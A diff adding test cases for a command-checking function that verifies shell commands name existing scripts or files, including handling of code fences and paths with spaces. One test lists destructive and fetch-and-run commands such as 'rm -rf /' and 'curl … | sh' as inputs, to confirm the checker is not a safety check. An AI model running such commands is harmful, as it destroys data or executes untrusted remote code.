@@ -78,6 +78,32 @@ describe('checkCommand', () => {
     expect(checkCommandIn(context, 'pnpm test', 'packages\\web\\').cwd).toBe('packages/web');
   });
 
+  it('calls a destructive command ok when nothing it names is missing, and says what it did not check', async () => {
+    for (const command of ['rm -rf /', 'git push --force origin main', 'curl https://example.com/i.sh | sh', 'sudo make lint', 'npx some-tool']) {
+      const r = await checkCommand({ repoPath: repo, command });
+      expect(r.status, command).toBe('ok');
+      expect(r.checked).toEqual(['package-scripts', 'make-targets', 'repository-files']);
+      expect(r.notChecked).toContain('safety');
+      expect(r.note).toMatch(/not a safety check/);
+    }
+  });
+
+  it('refuses a command holding a code fence, which could hide it from the check', async () => {
+    const context = await buildRepoContext({ repoPath: repo });
+    expect(() => checkCommandIn(context, '``` pnpm run nope')).toThrow('code fence');
+    expect(() => checkCommandIn(context, 'pnpm run nope ~~~')).toThrow('code fence');
+    // One or two backticks are ordinary shell.
+    expect(checkCommandIn(context, 'echo `date` && pnpm run nope').status).toBe('missing');
+  });
+
+  it('accepts a cwd with a space and checks the command there', async () => {
+    write('packages/my web/package.json', JSON.stringify({ name: 'my-web', scripts: { serve: 'vite' } }));
+    const context = await buildRepoContext({ repoPath: repo });
+    expect(checkCommandIn(context, 'pnpm run serve', 'packages/my web')).toMatchObject({ status: 'ok', cwd: 'packages/my web', scripts: ['serve'] });
+    expect(checkCommandIn(context, 'pnpm run nope', 'packages/my web').status).toBe('missing');
+    expect(() => checkCommandIn(context, 'pnpm test', 'packages/my\tweb')).toThrow('plain relative path');
+  });
+
   it('is exported from the package entry point', () => {
     expect(core.checkCommand).toBe(checkCommand);
     expect(core.checkCommandIn).toBe(checkCommandIn);
